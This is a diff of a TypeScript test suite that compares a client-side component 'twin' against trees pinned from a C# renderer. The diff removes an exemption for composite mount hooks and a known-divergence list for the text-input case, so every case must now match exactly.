   // the key itself rather than by tag, and only there — a scroll handler anywhere else still counts.
   const scrollView = 'data-eq-scroll' in (node.attributes ?? {});
-  // A COMPOSITE's mount hook is the client's alone: it keeps the host it gives the keyboard back to
-  // (Navigable.FocusVersion, #1532), and the server has no keyboard to give. Recognised by the composite's
-  // own role, and only there: a mount hook anywhere else still counts.
-  const composite = node.attributes?.role === 'tree' || node.attributes?.role === 'grid';
   result.events = Object.keys(node.events ?? {})
     .filter(
       (name) =>
         !(entry && CLIENT_ONLY_EVENTS.has(name)) &&
-        !(scrollView && name === 'scroll') &&
-        !(composite && name === 'eq:mounted'),
+        !(scrollView && name === 'scroll'),
     )
     .sort();
   result.children = (node.children ?? []).map(canonical);
   return result;
 }
-
-/**
- * Cases whose trees do NOT agree yet, each for a reason worth writing down rather than papering
- * over. They still run: the assertion is inverted, so the day a case starts agreeing the suite
- * fails and the entry comes out — the list can only shrink.
- *
- * - `text-input`: the twin gives the empty helper line a text node and C# gives the span no child
- *   at all, so the client's tree has one node the server's HTML does not. That is the shape the
- *   forms work already met once — an empty SSR text the reconciler never filled — and fixing it
- *   is a hydration decision in TextInput, which is someone else's open work right now.
- */
-const KNOWN_DIVERGENCES = new Set(['text-input']);
 
 describe('component parity: the twin lowers to the tree C# lowers to', () => {
   const pinned = fixture as Record<string, unknown>;
@@ -1500,8 +1769,7 @@ describe('component parity: the twin lowers to the tree C# lowers to', () => {
   });
 
   for (const [name, { node, presses }] of Object.entries(built)) {
-    const known = KNOWN_DIVERGENCES.has(name);
-    it(`${name} lowers identically${presses.length > 0 ? ' through its presses' : ''}${known ? ' (known divergence)' : ''}`, () => {
+    it(`${name} lowers identically${presses.length > 0 ? ' through its presses' : ''}`, () => {
       const actual = inLinkLanguage(name, () => frames(node, presses));
       // A structural mismatch reads as "expected {…} to deeply equal {…}" and tells you nothing
       // about WHERE. EQ_PARITY_DIFF=1 prints both trees so the differing attribute is visible.
@@ -1510,15 +1778,6 @@ describe('component parity: the twin lowers to the tree C# lowers to', () => {
           `\n=== ${name}\n--- C#\n${JSON.stringify(pinned[name], null, 1)}` +
             `\n--- twin\n${JSON.stringify(actual, null, 1)}`,
         );
-      }
-      if (known) {
-        // Recorded rather than hidden, and the list may only SHRINK: a case in it still runs, so
-        // the day it starts agreeing the test says so and the entry comes out.
-        expect(
-          JSON.stringify(actual),
-          `${name} now AGREES — remove it from KNOWN_DIVERGENCES`,
-        ).not.toEqual(JSON.stringify(pinned[name]));
-        return;
       }
       expect(actual).toEqual(pinned[name]);
     });
